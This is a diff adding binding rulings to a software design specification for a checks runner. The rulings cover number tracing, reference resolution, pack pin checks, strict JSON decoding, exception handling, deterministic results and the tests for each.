+6. **A `skip_when` that holds `$` anywhere is L006** (M5-2-15; minor). Binds M5-2. Amends 6.2's parse rule (M5a.md:317-319).
+   - `conditions.parse` drops a leading `$` from a path (plan/conditions.py:5, :78, :178): `$args.label_time_column is null`
+     parses to the path `args.label_time_column`, and `validate_roots` gives `()`. 6.2's mechanism alone never refuses the
+     `$` that M5-D5 and 13's row forbid.
+   - A `skip_when` that holds the character `$` is L006 at its key's line, before it is parsed; then `conditions.parse`,
+     `validate_roots(ast, ("artifact", "args"))` and the floor rule apply (L006). A `$` inside a string literal is refused
+     too: the tree holds exactly two `skip_when` lines (ml.validation_design checks.yaml:10, :29), and neither needs one. The
+     rule needs no lexer and no private import (the tokenizer is the private `_tokenize`) and reads M5-D5's "written without
+     `$`" literally.
+   - Tests: both shipped forms are L006; Revision 3's text loads.
+
+7. **`NumberToken` carries M4b's tokenizer** (M5-2-04; major). Binds M5-2. Supersedes 6.5's `NumberToken` block
+   (M5a.md:424-433), its line on `trace_numbers` (:435), rule 5's "a p token (`p_op` set)" (:484) and 13's `numbers.py` Owns
+   (M5a.md:1238).
+   - The frozen type cannot hold what `trace_numbers` needs. A P match with no operator, or with a word or punctuation
+     operator (`of`, `is`, `was`, `at`, `under`, `below`, `above`, `equal(s)`, `:`, `~`, `,`, U+2248), makes a p token
+     (artifacts/numbers.py:52, :57-58, :175-187), which `p_op` "" would call "not a p token". M4b replaces and lists
+     `text[lead:end]` with the unit left in place (:196-199), which a span through the unit cannot give.
+   - Fields: `start` is where the sign (when it belongs to the number) or the digits start (M4b's `lead`); `end` and `text`
+     run through the unit, so rule 6 (b) reads after it; `number_end: int` is the end of the exponent; `value`, `decimals`
+     and `exponent` as M4b; `unit` is "", "%" or "pp" (a "percentage point(s)" unit is "pp"), and a range's lower bound takes
+     its upper bound's; `p: bool` is true when the token ends a P match, with any operator or none; `p_op` is "=", "<", "<=",
+     ">" or ">=" (U+2264 and U+2265 normalised), else "".
+   - Rule 5 reads "a p token (`p` true)". `untraced` and `cut_text` list `text[start:number_end]`, as M4b does.
+   - M5-2's Owns in `artifacts/numbers.py`: `NumberToken`, `number_tokens`, `traced_by`, the body of `trace_numbers`
+     (identical behaviour, keeping `_near`'s sorted-bisect lookup), `__all__` and the module docstring. `NumberSources`,
+     `number_sources`, `REMOVED` and what `trace_numbers` returns do not change.
+   - Tests: `number_tokens("p of 0.05")` gives one token with `p` true and `p_op` ""; `tests/artifacts/test_numbers.py` and
+     the publisher's tests pass unchanged.
+
+8. **A p token is never literal** (M5-2-05; major). Binds M5-2. Amends 6.5 rule 6 (M5a.md:490-495).
+   - Rule 6 (a) and (c) let an unanchored "significant (p < 0.05, alpha = 0.05)" pass through the param `alpha` or a request
+     number, while M4b traces a p token only against p values (artifacts/numbers.py:188-195), and a param never traces a p
+     claim.
+   - Rule 6 (a), (b) and (c) never apply to a token whose `p` is true, in any section, `## Pre-registration` included. An
+     unbound p token is `untraced`.
+   - Golden cases (`number_matcher.v1.json`): that sentence with params `{alpha: 0.05}` and no anchor (the 0.05 after p
+     `untraced`, the 0.05 after alpha `literal`); inside `## Pre-registration`, "reject H0 when p < 0.05" gives 0.05
+     `untraced`, while Revision 4's alpha line stays `literal` (M5a.md:509-511); a request "Is p < 0.05?" does not make
+     "p < 0.05" literal.
+
+9. **Source values come only from computed artifact sources, through one pointer walk** (M5-2-14, N6 and OQ5; minor). Binds
+   M5-2; M5-4 reuses `source_values`. Amends 6.5's `SourceValues` (M5a.md:438-444), rule 4 (:479-482), rule 5's
+   `locator_too_coarse` clause (:487-489) and the reading of 6.6's floor (:546-551).
+   - "Traces numbers" is not `problem` None alone: a resolved evidence source also has `sha256` set and `problem` None
+     (runtime.py:2044).
+   - `SourceValues` are built only for a source with `kind` "artifact", `sha256` set and `problem` None. Evidence and
+     `tool_result` sources never feed them. A number bound to a claim whose only source is an evidence item is `untraced` and
+     named in `details.untraced`: fail closed until M6, since evidence text is untrusted and M6 adds its verbatim re-check.
+   - `SourceValues` gains `scalar: bool = False` (the locator resolves to one JSON number), so M5-1 ruling 3 (c) can tell a
+     scalar from an object with one numeric leaf (M5a.md:2266-2268).
+   - `checks/claims.py` exports `source_values(value: Json, pointer: str) -> SourceValues`. It walks a pointer as M5-R's
+     resolver does (runtime.py:2016-2022: `~1` decoded before `~0`, an index of `0` or of up to 15 digits with no leading
+     zero, no percent-decoding); a pointer it cannot walk gives empty `SourceValues` (fail closed). Its caller decodes the
+     blob at most `PROFILE_MAX_BYTES` (runtime.py:182) with ruling 14's strict JSON. M5-R's walker is the private
+     `_Attempt.json_at` (runtime.py:2001-2023), which returns a problem code, not a value.
+   - Rule 4 reads "every source present in `sources`". `locator_too_coarse` goes into `NumberMatch.coarse: tuple[str, ...] =
+     ()` (claim ids) and into `details`, never into `ResolvedSource`, which M5-R fixes before the checks run
+     (runtime.py:1921).
+   - Tests (`tests/checks/test_claims.py`): over one fixture, for "/a", "/a~1b", "/~01", "/0", "/00", "/-", a 15-digit and a
+     16-digit index and "/1e3", `_Attempt.json_at` (through a stub holding `ctx.blobs`) returns None exactly when
+     `source_values` finds a value, and "/~01" reads the key "~1"; "" reads the whole artifact, as `resolve_source` does
+     (runtime.py:1963); a claim whose only source is a resolved evidence item stays `untraced` though the bundle holds the
+     bound number as a leaf.
+
+10. **The two goldens' formats** (M5-2-17; minor). Binds M5-2; M5-4 reuses the matcher golden. Amends 6.5's golden paragraph
+    (M5a.md:498-514) and gives 13's `checks_report.v1.json` its cases.
+    - `contracts/golden/number_matcher.v1.json`: cases of `{name, text, params, request, prereg_numbers, artifacts, claims,
+      expected}`, where `artifacts` maps a sha256 to raw artifact JSON and each claim names its sources' pointers, so the
+      golden pins `source_values` as well as `match_numbers`. Its cases: 6.5's and Revisions 3 to 5's (M5a.md:498-514), M5-1
+      ruling 3 (d)'s table (M5a.md:2273-2282), ruling 8's three, and S1's and S2's.
+    - `contracts/golden/checks_report.v1.json`: one `ChecksReport` per `CheckOutcome` effect, plus a skipped outcome, a critic
+      ref and a deviation, each as `jcs`.
+
+11. **The runner resolves acceptance arguments, bounded, and takes a method record only from `tables.evaluate`** (M5-2-07;
+    major). Binds M5-2 and M5-R (its follow-up commit). Amends `PlatformInputs.args` "(resolved)" (M5a.md:365-367) and 6.2's
+    bindings (:334-336).
+    - `CheckSpec.args` keeps `$steps.*` strings (plan/ir.py:231), and the runtime passes the spec unchanged
+      (runtime.py:2068-2069). `resolve_refs` (public, runtime.py:564-576) gives a bare reference's alias and a path's JSON
+      value, only through the checked step's inputs (:527-551); `_walk` decodes the blob with `json.loads` and no bound
+      (:509-513). `hypothesis_test.md:85` passes `choice: $steps.select.method`, a bare reference.
+    - The runner first replaces each whole-string `$prereg.<path>` of `spec.args` by its ruling-12 value (`resolve_refs`
+      alone reads `$prereg` from the locked block with no overlay, runtime.py:552-561), then resolves the rest with
+      `runtime.resolve_refs(..., ctx=ctx, inputs=runtime.resolve_inputs(ctx), max_bytes=PROFILE_MAX_BYTES)` inside ruling 14's
+      catch: `MissingRef` and the other caught classes give `error`.
+    - An argument a check reads as a method record (`args.choice`, `args.alternatives`, or a path into one) must come from a
+      step input whose producer is a `tables.evaluate` tool step, else `error` (6.2's rule for `cv_choice`). One that
+      resolved to an alias is read from the CAS, at most `PROFILE_MAX_BYTES` with ruling 14's strict JSON, and validated as
+      `MethodChoice`.
+    - M5-R adds `max_bytes: int | None = None` to `resolve_refs` and passes it to `_walk`, which raises
+      `RefTooLarge(MissingRef)` before it decodes a larger blob; tool steps keep None (runtime.py:2201 unchanged). The runner
+      passes `PROFILE_MAX_BYTES`, and `RefTooLarge` gives `error` `checks_payload_too_large`. That commit is in M5-2's base
+      (the delivery order, items 2 and 3), so M5-2 builds this resolution and its test of the bound on it.
+    - Tests (`tests/checks/test_runner.py`): a bare `$steps` argument to a `tables.evaluate` record validates as
+      `MethodChoice`; the same bound to an agent step's `method_choice.json` is `error`; a `$steps` path into non-JSON bytes
+      is `error`, not an escaped exception; a `$steps` argument into a non-JSON blob of `PROFILE_MAX_BYTES + 1` bytes gives
+      `checks_payload_too_large`. M5-R (`tests/engine/test_runtime_m5.py`): `resolve_refs` with `max_bytes` raises
+      `RefTooLarge` on that blob, and its tool-step tests stay unchanged.
+    - So no blob a check reads is decoded unbounded, and no agent-written record reaches a check by a path.
+
+12. **`$prereg` arguments resolve against the overlaid pre-registration** (OQ4; minor). Binds M5-2. Is the run-time half of
+    B-77 (X2); M5-1 ruling 27 stays open only for its content binding, which is M5-7's.
+    - `resolve_refs` resolves `$prereg.<path>` from the plan's pre-registration as locked (runtime.py:552-561). One shipped
+      acceptance argument reads it: `model.holdout_fingerprint_match`'s `expected: $prereg.holdout_fingerprint`
+      (cookbooks/ml/tabular_classification.md:160), a pack check that does not run in M5a (no `KernelChecks`, M5a.md:345).
+    - M5-2 resolves `$prereg.<path>` against `overlay(ctx.plan.preregistration, deviations)` (checks/models.py:115), with
+      `resolve_refs`' addressing, as 6.4's "every check that compares with locked values" sentence asks (M5a.md:395-397).
+      With no approved deviation that is the locked value; a `DeviationError` gives `error`. So a step the owner allowed to
+      deviate does not fail a check that reads the deviated path, and the deviation it passes under is owner-approved,
+      recorded as `plan.deviation` and published (M5-D22).
+    - Approved refs reach `deviations=` from commit 3 on: its `run_checks` passes `deviations=self.approved()`, the attempt's
+      approved `DeviationRef`s in decision order (runtime.py:2265-2266 and :1878-1880 of its tree; `()` at 06b29f4's
+      :2068-2069).
+    - Test (`tests/checks/test_runner.py`): an approved `hypotheses.H1.alpha` of 0.1 resolves `$prereg.hypotheses.0.alpha` to
+      0.1.
+
+13. **The plan's pins decide which content a check reads, and a changed pack fails the attempt** (M5-2-09; major). Binds
+    M5-2. Amends `PlatformInputs` (M5a.md:365-367) and the `schema.json` and `schema.method_choice_within_options` rows
+    (:384-385); widens M5-2's Owns in `plan/skills.py` by one defaulted `LoadedPack` field.
+    - The loader keeps schema ids, no documents (plan/skills.py:90, :284-286; plan/catalogue.py:38, :108-113); plans pin pack
+      and table digests (plan/compiler.py:1365-1366); 7.7 makes a changed pack the attempt failure `pack_changed` "before any
+      check runs" (M5a.md:767-768; M5b-D3, M5b.md:21).
+    - `PlatformInputs` gains `catalogue: Catalogue` (the runner's). The loader keeps each template's parsed document, from the
+      bytes the pack digest hashed, in a defaulted `LoadedPack` field, as `_load_pack_with_tables` keeps tables
+      (plan/skills.py:242-295).
+    - Before a check uses a pinned pack's template or a pinned table, the runner compares the live digest with the plan's pin
+      (`Pins.skills`, `Pins.tables`). A live item that is missing or whose digest differs raises
+      `StepKindUnavailable(f"pack_changed:{pack}")`, which `drive()` turns into `failed`/`error` with the finish
+      (runtime.py:1088). It is never a check status: an `error` under `on_fail: warn` would pass a changed pack, which
+      Revision 8 removed `pack_changed` from `CHECK_ERROR_CODES` to prevent (M5a.md:1688-1690).
+    - `schema.json` uses the template of the pack that provides `args.schema`; an id found only in `contracts/schemas`
+      (unpinned) is `error`. `schema.method_choice_within_options` reads `catalogue.tables[choice.table]`; a record whose
+      `digest` is not the pin is `error`.
+    - The validator is `jsonschema.Draft202012Validator(template, registry=referencing.Registry())`. The default registry
+      fetches any non-local `$ref` with `urlopen` (jsonschema/validators.py:108-133, :238-241 in the venv), and
+      `referencing.Registry()` refuses (referencing/_core.py:293-294, :329). A non-local `$ref`, `SchemaError` and
+      `Unresolvable` give `error`, caught by name: they derive from `Exception`, not `ValueError`
+      (jsonschema/exceptions.py:50, :200, :209; referencing/exceptions.py:98).
+    - The message is a fixed template: the error count and each error's keyword and schema path (pinned template text,
+      printed bare); never `ValidationError.message`, which echoes the instance. Instance paths and values go to `details`.
+      N3 fixes the errors' order.
+    - Tests (`tests/checks/test_platform_schema.py`): `schema.json` validates `split_spec.v1` from the pinned pack's
+      template; a pack whose template changed after pinning ends the attempt `pack_changed:<pack>` with no `check.*` event
+      for it; a template whose property `$ref` is `http://127.0.0.1:9/x` gives `error` with `socket.socket.connect` patched
+      to raise and never called; a malformed template gives `error`; the planted-value test with the three sentinels as a
+      key and as a value.
+
+14. **The runner's reports, and the exceptions it catches** (M5-2-16; major). Binds M5-2. Amends 6.3 (M5a.md:345-358) and is
+    the `check_id` guard Revision 15 leaves to M5-2 (M5a.md:3537-3540; M5-F ruling 22, :2195-2197).
+    - The runtime stores `report.result` as given and decides on `report.status` (runtime.py:2094-2097); `CheckReport` raises
+      `ValueError` when `ok` and `status` disagree (:309-315); `drive()` catches none of `ValueError`, `TypeError` and
+      `RecursionError` (:1067-1091), and an escaping exception loses the finish and its `later()` events (Revision 13 ruling
+      7). `RecursionError`, `BlobCorrupt` (artifacts/cas.py:60), `SubstrateError` and `Fenced` (engine/substrate.py:72, :76),
+      `StepKindUnavailable` (engine/protocol.py:68), `BudgetExceeded` (engines/ledger.py:23) and `EngineError` (llm.py:111)
+      are all `RuntimeError`s; `BlobNotFound` and `MissingRef` are `LookupError`s (artifacts/cas.py:52; runtime.py:215).
+    - Reports: a skip returns `CheckReport(spec.id, ok=True, status="skipped")` with `result` None. Every other report has
+      `status = result.status`, `ok = status in ("pass", "warn")` and `result.check_id == spec.id`. A check never returns
+      `unreviewed`.
+    - Named codes (7.7; the message is exactly the code): a pack check with no `KernelChecks` gives
+      `checks_kernel_unavailable`; a kernel result with another id (M5-F ruling 22), or an estimator's `fail`, gives
+      `checks_output_invalid`; a blob above `PROFILE_MAX_BYTES`, `report.md` included, is not decoded and gives
+      `checks_payload_too_large`.
+    - Artifact JSON is parsed strictly: `NaN`, `Infinity`, duplicate keys and a number that overflows to infinity are
+      refused, with the message `output <name>: not strict JSON` (the plan's output name).
+    - Caught, exactly: `ValueError` (`DeviationError`, pydantic's `ValidationError`, `UnicodeDecodeError` and JSON errors
+      included), `LookupError`, `TypeError`, `RecursionError`, `BlobCorrupt`, `OSError` (a check's only I/O is the CAS), and
+      ruling 13's `jsonschema` and `referencing` classes. Each gives `error` whose message is the exception's type name only.
+    - Never caught: `RuntimeError` as such, `SubstrateError` or `Exception`. `StepKindUnavailable` (`pack_changed` included),
+      `BudgetExceeded`, `EngineError` and every `SubstrateError` reach `drive()` or the reconciler, so a fenced or cancelled
+      attempt stops and two workers never drive one run.
+    - The runner logs no message, no `details` and no exception text.
+    - Tests (`tests/checks/test_runner.py`): a check that raises `TypeError` gives `error` "TypeError" and keeps an earlier
+      `security.injection_suspect` in the finish; `Fenced` raised by a fake `ctx.blobs.get_bytes` inside a platform check
+      propagates out of `CheckRunner.run`; a kernel result with another id gives `checks_output_invalid`; a `result.json`
+      holding `1e999` is `error`; a `report.md` of `PROFILE_MAX_BYTES + 1` bytes gives `checks_payload_too_large`.
+
+15. **`repro.seeded` reads the attempt's tool results through a new keyword** (M5-2-06 and OQ7; major). Binds M5-R (its
+    follow-up commit) and M5-2. Amends `StepChecks.run` and `CheckRunner.run` (runtime.py:318-321; M5a.md:352-353),
+    `PlatformInputs` (:365-367) and `repro.seeded`'s row (:389).
+    - No input of the seam reaches the attempt's tool results: `StepContext` has no journal read (engine/program.py:130-148),
+      and `_Attempt.tool_texts` maps a text's sha256 to its call_seq with no tool name (runtime.py:1004, :1763). The stored
+      text is the unfiltered result (`digest_for_history`, runtime.py:1762); the note is
+      `<note>unseeded generator: use DSA_RNG</note>` (tools/sandbox_tools.py:80, :664).
+    - The keyword is `tool_results: tuple[tuple[str, Sha256Str], ...] | None = None`: the tool name and the sha256 of the
+      stored text of each ok durable tool call of the attempt, fresh or replayed, in call order. `PlatformInputs` gains it.
+    - M5-R adds it in its follow-up commit, not in commit 3, and in that commit updates its fake, whose `run` names every
+      keyword (tests/engine/test_runtime_m5.py:892). That commit is in M5-2's base (the delivery order, item 2).
+    - None means not wired: `repro.seeded` gives `error` with the fixed message
+      `repro.seeded: the attempt's tool results are not available`. Every shipped use is `on_fail: warn`
+      (stats/ab_test.md:72, :124; ml/tabular_classification.md:126; ts/forecast_univariate.md:81, :125), so it warns. `()`
+      means no ok tool call: `pass`. A `sandbox.exec` text that holds the note gives `warn`, with a fixed template and a
+      platform count; `details` list the sha256s of those texts; the check never quotes tool text.
+    - A tool step's own call is not in `tool_results` (the follow-up, section 2), so on a step of kind `tool` `repro.seeded`
+      gives `error` with the fixed message `repro.seeded: a tool step has no attempt tool results`, whatever `tool_results`
+      holds. `StepChecks.run` receives `ctx`, whose step carries the kind (runtime.py:340-341 of commit 3's tree;
+      engine/program.py:130-133). `dispatch` sends `agent_task`, `free` and `reduce` steps to the model loop
+      (runtime.py:1280-1281 of commit 3's tree), so they keep the rules above. Every shipped use is on an `agent_task` step
+      (stats/ab_test.md:62 and :106; ml/tabular_classification.md:113; ts/forecast_univariate.md:69 and :112), so no shipped
+      result changes.
+    - Tests: M5-2 (`tests/checks/test_platform_repro.py`): None gives `error`, `()` gives `pass`, a tool step's `ctx` gives
+      `error` with that message, also with `()` and with None, and a `sandbox.exec` text with the note gives `warn` and a
+      message with no tool text. M5-R: two `sandbox.exec` calls that return the same text pass two equal `(tool, sha256)`
+      pairs in call order, also when a re-drive replays them.
+
+16. **`report.why_not_present` takes a record or a set cell, each only from `tables.evaluate`** (M5-2-08 and OQ8; major).
+    Binds M5-2, and M5-7 under B-80. Amends 6.4's row (M5a.md:383).
+    - The only shipped user binds `alternatives: $steps.select.db_choice.selected.alternatives`
+      (cookbooks/db/select_engine.md:79): a set-cell string such as `{postgresql_recursive_cte,apache_age}` (`*` on a tie
+      row), from a table with `out.engine`, no `out.test` and prose `why_not` (skills/db.selection/tables/db_selection.csv:1-4;
+      `selected` holds raw cells, plan/tables.py:322-336). Read as frozen, the check errors on the string, or finds no
+      literal in the whole record and passes.
+    - `args.alternatives` may be (a) a `MethodChoice`: 6.4's literal set, plus the members of `selected.alternatives` when
+      that is a set cell; or (b) a set cell or a list of names: its members (`parse_cell`'s set syntax, plan/tables.py:132).
+      `*` gives no literal. Matching is 6.4's normalisation. Either is accepted only when resolved from a `tables.evaluate`
+      output (ruling 11); any other producer or shape is `error`, so an agent-written list never sets the literals.
+    - The shipped set-cell binding stays valid. The bare record, `$steps.select.db_choice`, is the canonical binding: the check
+      reads its `selected.alternatives`, which gives the same literals as the cell. M5-7 binds it when it reshapes the
+      cookbook under B-80.
+    - Tests (`tests/checks/test_platform_report.py`): on `db.select_engine`'s `adr` step, an ADR that omits `apache_age` fails
+      and one that names "PostgreSQL recursive CTEs" and "Apache AGE" passes; the same with `alternatives` bound to an agent
+      step's `method_choice.json` gives `error`.
+
+17. **A method record is checked against its pinned row and its platform input** (M5-2-18; major). Binds M5-2. Amends
+    `schema.method_choice_within_options`' row (M5a.md:385).
+    - `resolve_tie`, a planner `agent_task`, writes `db_choice` (cookbooks/db/select_engine.md:51-66), so the check compares
+      `chosen` with `options` the same agent wrote. Its planner cannot bind an output today (M5-1 ruling 15, M5a.md:2495), so
+      no shipped path reaches the hole.
+    - `chosen`, when set, must be in the parsed `out.options` of the pinned table's row that `rule_id` names
+      (`catalogue.tables[record.table]` under ruling 13's pin rule); the record's own `options` never suffice. A `rule_id`
+      that is not a row fails; a table the plan did not pin, or a record `digest` other than the pin, is `error`.
+    - When the step has a `method_choice.json` input from a `tables.evaluate` step, the output must also equal it in
+      `runtime._TIE_FIELDS` by `jcs` (runtime.py:211-212, as `_resolves` compares, :2474-2486), else fail. M5-2 imports the
+      private name with a test that fails if it moves; M5-R may export it in its follow-up commit. `_TIE_FIELDS` stays
+      M5-R's when `_resolves` passes to M5-3 (M5-3 ruling 4).
+    - Both rules apply, so the check holds with or without a platform input.
+    - Tests (`tests/checks/test_platform_method.py`): a `resolve_tie` output with its options widened by one engine and
+      `chosen` set to it fails, also with no platform input; an output equal to its input, `chosen` among the row's options,
+      passes.
+
+18. **`stat.prereg_followed` has one pure entry point, which stage 2a's script calls** (M5-2-10; major). Binds M5-2 and the
+    lead (the script). Amends 6.4 (M5a.md:364-367, :388) and delivery order 4 (:3337-3340).
+    - A platform check takes `PlatformInputs`, whose `StepContext` holds the run, plan, step, blobs, ledger and
+      `durable_call` (engine/program.py:130-148); only `prereg_projection` and `overlay` are pure (checks/models.py:57-148).
+      A script that re-implements the comparison could pass where the check fails.
+    - `checks/method.py` exports `prereg_followed(prereg: Preregistration | None, deviations: Sequence[DeviationRef],
+      results: Sequence[bytes | None]) -> CheckResult`. `results` are the CAS bytes of the step's declared `result.json`
+      outputs other than `claims` and `checks` (ruling 20), in declared order, None when unwritten. It decodes them itself,
+      with ruling 14's strict JSON and `PROFILE_MAX_BYTES`, so the script and the check decode alike. A missing
+      pre-registration is `error`, and so is a `DeviationError`. The platform check reads the blobs and calls it.
+    - The script builds `DeviationRef`s only from deviation gates decided `approve` whose `decided_by` matches
+      `^owner:[0-9]+$` (Revision 13 N7), with `field` and `proposed` from the stored `DeviationBody`, through a pure builder
+      beside `prereg_followed`. Commit 3 stores both under every policy (runtime.py:1913-1921 of its tree; `proposed` is the
+      `redact.scrub` copy its own `DeviationRef` holds, :1893 and :1906; under `local_only` only the `*_withheld` flags and
+      the fixed reason differ) and approves on the same rule (:1922; `_OWNER`, :232). The builder takes only the checked
+      attempt's gates, in call order, as `_Attempt.deviations` is per attempt (:1118): neither `core.gates` nor
+      `GatePayload` holds the attempt, so it recognises them by `gate_id(run_id, f'{step_id}:{attempt}:{seq}:deviation')`
+      (:1905; engine/state.py:187-188). It prints and records only the run id, step id, attempt, status and the
+      `CheckResult`'s sha256, never the message, the `details` or a `result.json` value, as M5b's check round prints only
+      ids, statuses and a sha256 (M5b.md:742-743).
+    - Tests (`tests/checks/test_platform_prereg.py`): the pure function and the platform check agree on every case of that
+      file; a gate approved by `timeout` or by `auto:x`, or a gate of another attempt, gives no `DeviationRef`.
+
+19. **One rule removes the paths still bound to `$steps`** (M5-2-11; minor). Binds the lead (ruling 1) and M5-2. Implements
+    6.4's "minus the paths whose locked value is still a `$steps.*` reference" (M5a.md:388).
+    - `deviation_paths` drops those paths and keeps no list, and `_STEPS_REF` and `_holds_ref` are private
+      (checks/models.py:73, :82-102). The case is reachable: a skipped producer's fact is never locked
+      (engine/schedule.py:605-606), so its `$steps` reference survives into the lock revision.
+    - The pre-step adds to `checks/models.py` `unlocked_paths(p) -> frozenset[str]` and `drop_paths(projection, paths) ->
+      dict`, which removes a top-level key, `locked.<k>`, or key `f` of the hypothesis with that id (an emptied `locked` stays
+      `{}` on both sides), with tests in `tests/test_checks_models_w0c.py`, as 51cb988 did. M5-2 never addresses a path
+      itself (Revision 13 ruling 2).
+    - Tests: the pre-step's, `unlocked_paths(p)` with `deviation_paths(p)` minus "alpha" is the projection's whole path set;
+      M5-2's, on a block whose `cv_scheme` holds a `$steps` reference, a member without `cv_scheme` passes
+      `stat.prereg_followed`.
+
+20. **`claims` and `checks` never count as authored `result.json` outputs** (M5-2-12; minor). Binds M5-3 and M5-2. Amends
+    4.2's "declares at least one `result.json` output" (M5a.md:205) and 6.4's "each declared `result.json` output" (:388).
+    - At T2 and T3 every agent step declares `claims` and `checks` as `result.json` outputs (M5a.md:191-193); a submit never
+      binds them (runtime.py:1847-1852), and they never carry a `prereg` member. Read literally, every T2 confirmatory
+      analyst step, report-only ones included, would get `stat.prereg_followed` and fail it.
+    - Both count only declared `result.json` outputs other than `claims` and `checks`.
+    - Tests: M5-3 (`tests/plan/test_compiler_m5.py`): a T2 confirmatory analyst step with only `report.md` and `figure.png`
+      gets `claims` and `checks` and no `stat.prereg_followed`. M5-2 (`tests/checks/test_platform_prereg.py`): a step whose
+      authored result carries the member passes while `claims` and `checks` are unwritten.
+
+21. **Batching pack checks is M5b's** (OQ6). Binds M5-2k. The runtime calls the runner once per spec (runtime.py:2064-2069),
+    and a batch of one is valid under `KernelChecks`' frozen signature (M5a.md:345-347). M5b settles round batching; a batch
+    keeps each check's own `CheckResult`, the `check_id` guard and `skip_when`.
+
+22. **The design check's readings where 6 is silent** (its answer 5). Binds M5-2.
+    - `CheckEntry` errors are L014 with their lines: `pydantic_issues`' L004 is remapped, as plan/skills.py:164 does for YAML.
+    - When a step has two `report.md` outputs, `report.numbers_traced` names an untraced number as `<output> line <n>` (M5-F
+      ruling 20, M5a.md:2174).
+    - "A confirmatory plan" in `report.prereg_adherence` is 10.2's: a pre-registration and at least one confirmatory step
+      (M5a.md:1002-1003).
+    - Outputs reach a check in declared order, without `claims` and `checks`; specs run one at a time in plan order
+      (runtime.py:2064-2069); every list in a result is in text order or sorted (N3).
+    - A check reads JSON artifacts and report text through `ctx.blobs`, the claims, `ctx.plan`'s params and
+      pre-registration, and the request's `text` (as intake and the publisher read it); never a dataset (`$dataset` is the
+      kernel's, M5b) and never an LLM. A written argument is printed only through `json.dumps` (S4), and no code in
+      `checks/` calls a model (S6).
+    - Left open, for M5-2 to state in its commit and its review to judge: `report.sections_present`'s line match (an exact
+      `## <heading>` line; case; trailing spaces) and how `report.prereg_adherence` recognises `primary_metric` and
+      `multiplicity`.
+
+**Items one review raised** (binding; M5-2's own):
+
+- **N1 (blocker): registering the ids turns six M3a catalogue assertions red.** 6.4 puts the 13 ids into every
+  `Catalogue.checks`, fixture catalogues included (M5a.md:362-364), while tests/plan/test_loader.py asserts exact contents:
+  :3040 (`sorted(catalogue.checks)` is the three demo ids), :3090, :3098 and :3134 (`catalogue.checks == {}` when packs are
+  out), :3120-3127 (an exact list of six) and :3128 (the packs over `catalogue.checks` are `{PACK, "demo.other"}`).
+  - The pre-step (X1) changes only those lines, to compare the pack entries,
+    `{k: v for k, v in catalogue.checks.items() if v.pack != "platform"}`, and `test_the_basic_content_root_loads_whole`
+    (:3033) gains one assertion: the platform entries are exactly `PLATFORM_CHECK_IDS`, with pack "platform" and 6.4's
+    defaults. Any other test the suite shows is listed in the commit, and none is weakened.
+- **N2 (major): `CheckEntry` is validated on top of M3a's checks, never instead of them.** test_loader.py:2807-2819 pins
+  "reads only the ids and the two defaults", and every entry in it fails `CheckEntry` (missing, `string_type` and
+  `extra_forbidden`). M3a's exact-issue tests (`expect_pack`, :2251-2265, compares the exact set of issues; `CHECK_ERRORS`,
+  :2662-2774 and :2790-2804; :2921-2940; :3143-3149) pass only if `CheckEntry` is validated solely on an entry that already
+  passed M3a's checks (the gate `len(issues) == before`, plan/skills.py:182).
+  - `plan/skills.py` keeps M3a's id, mapping and two-default checks and their messages byte for byte, and validates
+    `CheckEntry` only for an entry that passed them, under that gate; each `CheckEntry` error is L014 at the failing key's
+    mark, or at the entry's key when a field is missing. M5-2's Owns gains test_loader.py:2807-2819, rewritten to the frozen
+    format (a full entry loads; an unknown key, a binding outside BIND, a list `skip_when`, a missing `entry` and a missing
+    `citation` are each L014 at their line).
+  - Tests: `CHECK_ERRORS`, :2790-2804, :2921-2940 and :3143-3149 pass unchanged.
+- **N3 (major): a platform check's result is byte-stable across processes.** A check's filtered message enters the next turn's
+  journaled request (runtime.py:1874, :2081) and the check gate's findings (:2139-2145). Checks are not journaled, so a
+  re-drive re-runs them, and a message whose order depends on string hashing changes the replayed request
+  (`JournalDivergence`, substrate_reconciler.py:640) or the gate payload (`GateDiverged`, engine/gates.py:292-295).
+  jsonschema 4.26.0 iterates extra properties as a `set` (jsonschema/_keywords.py:40-44 in the venv): under `-I`, which
+  ignores `PYTHONHASHSEED`, five processes gave five orders of the same errors.
+  - Every platform check's `CheckResult` (message and `details`) is a pure function of its inputs; every list in it is in
+    text order or sorted, never in set or hash order; `schema.json` sorts jsonschema's errors by
+    `(jcs(list(error.absolute_path)), error.validator, error.message)` before it uses any; nothing that varies between drives
+    (the clock, `ctx.drive`) enters a result.
+  - Test (`tests/checks/test_check_determinism.py`): each platform check on fixed inputs, run in subprocesses with
+    `PYTHONHASHSEED` 0, 1 and 4242, gives equal `jcs(result)`, with `schema.json` on `hypothesis_result.v1` and
+    `n = {a: -1, b: -2, c: -3}` among them. The subprocesses run without `-I` and `-E`, on the pattern of
+    tests/plan/test_determinism.py:86-96.
+- **N4 (major): the runner checks a pack's pin before it uses any of its content.** The runner reads each pack's `CheckEntry`
+  (`skip_when`, `binds`, `args`) from the catalogue loaded at worker start and evaluates `skip_when` before any `KernelChecks`
+  call (M5a.md:337-340; Revision 13 ruling 12), so M5b-D3's pin check in `SandboxChecks` (M5b.md:21, :59-60) never sees a
+  skipped check, and a pack edited after compile could skip a D8 floor check on a re-drive.
+  - Before using a pack's entry, template or table, the runner compares `catalogue.packs[pack].digest` with the plan's
+    `Pins.skills` entry; a missing pack, a missing pin or a different digest raises
+    `StepKindUnavailable(f"pack_changed:{pack}")` (ruling 13's rule, extended to entries).
+  - Test: a fixture pack whose `leak.temporal_split` `skip_when` changes after pinning ends the attempt `failed`/`error` with
+    `pack_changed:<pack>`, no `check.*` event for that check and no `KernelChecks` call.
+- **N5 (major): one public binding resolver, which M5-2k calls too.** `KernelChecks.run` receives raw
+  `(CheckSpec, CheckEntry, LoadedPack)` entries (M5a.md:345-347), M5b says only "Bindings are resolved by M5a 6.2"
+  (M5b.md:60), and M5a's production resolves no binding (no kernel), so M5-2k could write the D8 floor input rules a second
+  time.
+  - M5-2 exports `async resolve_binds(spec, entry, *, ctx, outputs, args) -> dict[str, Json]` in `checks/binds.py`, applying
+    6.2's rules with the floor rules (`cv_choice` only from a `tables.evaluate` producer, else null; null with no such input);
+    JSON read at most `PROFILE_MAX_BYTES`, strictly; `$dataset.<name>` gives `{sha256, kind}` for M5b to stage; an unresolved
+    binding raises `BindError` (a `ValueError` naming the binding), which gives `error`. M5b's `SandboxChecks` calls it, and
+    M5b's next revision says so.
+  - Tests: Revisions 6 and 7's `cv_choice` cases and the unresolved-binding case call `resolve_binds` directly.
+  - `viz.charts` binds `$artifact.dataset` (checks.yaml:48, :56, :96, :116, :127, :139), which 6.2 reads as JSON; if that
